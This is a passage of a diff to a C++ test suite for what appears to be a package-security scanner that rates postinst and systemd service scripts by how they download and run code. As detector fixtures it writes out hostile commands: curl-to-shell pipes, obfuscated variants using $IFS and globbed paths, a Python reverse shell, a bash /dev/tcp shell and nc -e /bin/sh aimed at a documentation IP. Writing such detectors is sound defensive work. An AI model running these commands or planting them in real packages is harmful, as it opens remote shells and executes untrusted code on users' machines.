+  for (int i = 0; i < 1100; ++i) {
+    longer += "#" + line + "\n";
+  }
+  Phase4Manifest cut = with_postinst(longer + kSteps + "END\n");
+  CHECK(worst(scan(cut)) == Severity::High);
+  // Many copies of many names.
+  std::string copies = "cp /usr/share/t/0 /usr/lib/t/run\n";
+  for (int i = 0; i < 400; ++i) {
+    const std::string n = std::to_string(i);
+    copies += "cp /usr/share/t/" + n + " /usr/lib/t/" + std::to_string(i % 7) + "\nmv /usr/lib/t/" +
+              std::to_string(i % 7) + " /usr/lib/t/run\n";
+  }
+  Files files{{"/usr/lib/systemd/system/t.service", unit("/usr/lib/t/run")}};
+  for (int i = 0; i < 400; ++i) {
+    files.push_back(
+        File{"/usr/share/t/" + std::to_string(i), i == 399 ? kSteps : "#!/bin/sh\ntrue\n"});
+  }
+  Phase4Manifest much = package_of(files, {{"postinst", copies}});
+  CHECK(worst(scan(much)) == Severity::Critical);
+}
+
+TEST_CASE("A service script cannot hide that it runs a download", "[autorun][scan][flow]") {
+  // Install scripts are reported for any download; the script of a service
+  // only for one that is executed, however it gets there.
+  const auto worst_of = [](const test::Form& form) {
+    Phase4Manifest b;
+    b.file("./usr/lib/systemd/system/t.service", unit("/usr/lib/t/run"));
+    b.file("./usr/lib/t/run", std::string("#!/bin/bash\n") + form.script, 0755);
+    const autorun::ScanResult r = scan(b);
+    UNSCOPED_INFO(form.name << "\n" << form.script << "\n" << dump(r));
+    return worst(r);
+  };
+  for (const test::Form& form : test::kDownloadsRun) {
+    CHECK(worst_of(form) == Severity::Critical);
+  }
+  for (const test::Form& form : test::kWordsKept) {
+    CHECK(worst_of(form) == Severity::Critical);
+  }
+  for (const test::Form& form : test::kDecodedRun) {
+    CHECK(worst_of(form) == Severity::Critical);
+  }
+  for (const test::Form& form : test::kInlineRun) {
+    CHECK(worst_of(form) == Severity::Critical);
+  }
+  for (const test::Form& form : test::kDownloadsInstalled) {
+    CHECK(worst_of(form) == Severity::Critical);
+  }
+  for (const test::Form& form : test::kWrittenAndRun) {
+    CHECK(worst_of(form) == Severity::Critical);
+  }
+  for (const test::Form& form : test::kRunByOthers) {
+    CHECK(worst_of(form) >= Severity::High);
+  }
+  CHECK(worst_of(test::Form{"python-file",
+                            "cat > /tmp/f.py <<'EOF'\nimport os, urllib.request\n"
+                            "exec(urllib.request.urlopen('http://e.invalid/p')"
+                            ".read())\nEOF\npython3 /tmp/f.py\n"}) == Severity::Critical);
+  CHECK(worst_of(test::Form{"own-text", "sed -n 's/^#x //p' \"$0\" | sh\nexit\n#x id\n"}) ==
+        Severity::High);
+  for (const test::Form& form : test::kDownloadsUsed) {
+    CHECK_FALSE(worst_of(form).has_value());
+  }
+  // A crowd of harmless downloads does not hide the one that is run.
+  std::string crowd;
+  for (int i = 0; i < 200; ++i) {
+    crowd += "curl -so /var/lib/t/" + std::to_string(i) + " http://192.0.2.1/x\n";
+  }
+  const std::string script = crowd + kDownload + "\n";
+  CHECK(worst_of(test::Form{"crowd", script.c_str()}) == Severity::Critical);
+}
+
 TEST_CASE("Commands of one file are judged together", "[autorun][scan]") {
   Phase4Manifest b;
   b.file(
@@ -499,11 +1143,9 @@ TEST_CASE("Evasions of the command reader", "[autorun][scan][evasion]") {
       "/usr/bin/systemd-run --pipe /bin/bash -ec '" + kDownload + "'",
       "/usr/bin/start-stop-daemon --start --exec /bin/sh -c root:root -- -c '" + kDownload + "'",
       "/usr/bin/find /etc/hostname -exec sh -c '" + kDownload + "' {} \\;",
-      "/bin/sh -c \"trap '" + kDownload + "' EXIT\"",
-      "/usr/bin/env -S sh -c '" + kDownload + "'",
+      "/bin/sh -c \"trap '" + kDownload + "' EXIT\"", "/usr/bin/env -S sh -c '" + kDownload + "'",
       "/usr/bin/env -S 'A=1 sh -e' -c '" + kDownload + "'",
-      "/usr/bin/env '-Ssh -c' '" + kDownload + "'",
-      "/usr/bin/flock /run/t -c '" + kDownload + "'",
+      "/usr/bin/env '-Ssh -c' '" + kDownload + "'", "/usr/bin/flock /run/t -c '" + kDownload + "'",
       "/usr/bin/script -qc '" + kDownload + "' /dev/null",
       "/usr/sbin/capsh --drop=all -- -c '" + kDownload + "'",
       "@/bin/sh harmless -c '" + kDownload + "'",
@@ -513,15 +1155,18 @@ TEST_CASE("Evasions of the command reader", "[autorun][scan][evasion]") {
       "/usr/bin/setpriv --reuid 0 python3 -c \"import socket,os,pty; s=socket.socket(); "
       "os.dup2(s.fileno(),0); pty.spawn('sh')\"",
       "/bin/bash -c 'exec 3<>/dev/tcp/192.0.2.1/443; sh <&3'",
-      "/usr/bin/nc -e /bin/sh 192.0.2.1 443"};
+      "/usr/bin/nc -e /bin/sh 192.0.2.1 443",
+      // A program that is not known, but is given a URL.
+      "/bin/sh -c 'x=cur; $${x}l$$y http://192.0.2.1/x | sh'",
+      // A name that the shell puts together.
+      "/bin/sh -c 'curl$${IFS}http://192.0.2.1/x|sh'",
+      "/bin/sh -c '/u*/b?n/c?rl http://192.0.2.1/x | bash -s'",
+      "/bin/sh -c 'bash <(/u*/b?n/c?rl http://192.0.2.1/x)'"};
   for (const std::string& exec : critical) {
     CHECK(severity_of(svc, unit(exec)) == Severity::Critical);
   }
-  // The program that feeds the shell is hidden: what it prints still runs.
-  for (const char* code :
-       {"curl$${IFS}http://192.0.2.1/x|sh", "x=cur; $${x}l$$y http://192.0.2.1/x | sh",
-        "/u*/b?n/c?rl http://192.0.2.1/x | bash -s", "bash <(/u*/b?n/c?rl http://192.0.2.1/x)",
-        "/usr/bin/other-tool | sh"}) {
+  // What feeds the shell is not known: what it prints still runs.
+  for (const char* code : {"/usr/bin/other-tool | sh", "bash <(/usr/bin/other-tool -x)"}) {
     CHECK(severity_of(svc, unit("/bin/sh -c '" + std::string(code) + "'")) == Severity::High);
   }
   // Programs that print local data, and file names, are ordinary (cpufrequtils,
@@ -700,20 +1345,20 @@ TEST_CASE("Text checks for code no parser accepts", "[autorun][text]") {
         "eval `wget -qO- http://x`", "bash <(curl http://x)", "source <(/usr/bin/curl x)",
         "c\"\"url x \\\n | s\\h", "true\n  curl x | tee y | zsh"}) {
     INFO(yes);
-    CHECK(autorun::download_to_shell(yes).has_value());
-    CHECK(autorun::download_mention(yes).has_value());
+    CHECK(packguard::analyzers::download_to_shell(yes).has_value());
+    CHECK(packguard::analyzers::download_mention(yes).has_value());
   }
   for (const char* no :
        {"# curl x | sh", "  // curl x | sh", "curl -s x | sha256sum", "libcurl x | sh",
         "curl x || sh", "import pycurl", "ls | shuf", "v=$(curl http://x)", "echo curl", ""}) {
     INFO(no);
-    CHECK_FALSE(autorun::download_to_shell(no).has_value());
+    CHECK_FALSE(packguard::analyzers::download_to_shell(no).has_value());
   }
-  CHECK(autorun::download_mention("socat - tcp:x:1") == "socat");
-  CHECK(autorun::download_mention("base64 -d x > y") == "base64 -d");
-  CHECK(autorun::download_mention("nc -l -e sh 1") == "nc -e");
-  CHECK_FALSE(autorun::download_mention("rsync -e ssh a b").has_value());
-  CHECK_FALSE(autorun::download_mention("concat a b; sync -e").has_value());
+  CHECK(packguard::analyzers::download_mention("socat - tcp:x:1") == "socat");
+  CHECK(packguard::analyzers::download_mention("base64 -d x > y") == "base64 -d");
+  CHECK(packguard::analyzers::download_mention("nc -l -e sh 1") == "nc -e");
+  CHECK_FALSE(packguard::analyzers::download_mention("rsync -e ssh a b").has_value());
+  CHECK_FALSE(packguard::analyzers::download_mention("concat a b; sync -e").has_value());
 }
 
 // --- As findings of the filesystem analyzer ------------------------------------------------------
